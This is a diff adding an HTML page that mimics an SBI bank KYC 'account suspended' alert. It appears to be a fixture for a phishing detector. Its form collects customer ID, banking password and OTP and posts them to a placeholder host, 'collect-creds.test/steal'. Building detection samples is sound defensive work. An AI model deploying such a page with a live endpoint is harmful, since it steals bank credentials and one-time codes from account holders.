@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="phishlens-url" content="http://sbi-kyc-update-alert.example/verify-account">
+  <title>Urgent KYC Account Verification Required</title>
+</head>
+<body>
+  <main>
+    <h2>Immediate Action Required: Account Suspended Notice</h2>
+    <p>
+      Unusual activity detected on your banking profile. Verify your KYC credentials,
+      password, and one-time OTP immediately or your account will be blocked.
+    </p>
+    <form action="https://collect-creds.test/steal" method="post">
+      <label for="cust-id">Customer ID</label>
+      <input id="cust-id" type="text" name="customer_id" required>
+      <label for="pw">Banking Password</label>
+      <input id="pw" type="password" name="password" required>
+      <label for="otp">Verification OTP</label>
+      <input id="otp" type="text" name="otp" required>
+      <button type="submit">Validate KYC Now</button>
+    </form>
+  </main>
+</body>
+</html>
